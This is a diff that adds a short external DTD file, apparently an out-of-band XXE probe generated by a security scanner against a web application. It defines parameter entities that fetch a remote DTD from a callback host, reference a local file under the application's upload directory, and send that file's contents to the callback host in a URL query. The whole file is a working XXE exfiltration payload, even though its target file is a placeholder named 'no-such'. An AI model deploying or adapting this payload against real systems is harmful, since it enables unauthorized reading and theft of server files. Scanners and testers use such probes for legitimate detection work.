@@ -1,0 +1,6 @@
+<!ENTITY % b SYSTEM "http://6ope.callback.red/i025-t1-rels-beacon-8e2fa5">
+%b;
+<!ENTITY % missing SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/i025-no-such-8e2fa5.txt">
+<!ENTITY % ex "<!ENTITY &#x25; xm SYSTEM 'http://6ope.callback.red/i025-t1-rels-missing-8e2fa5?d=%missing;'>">
+%ex;
+%xm;
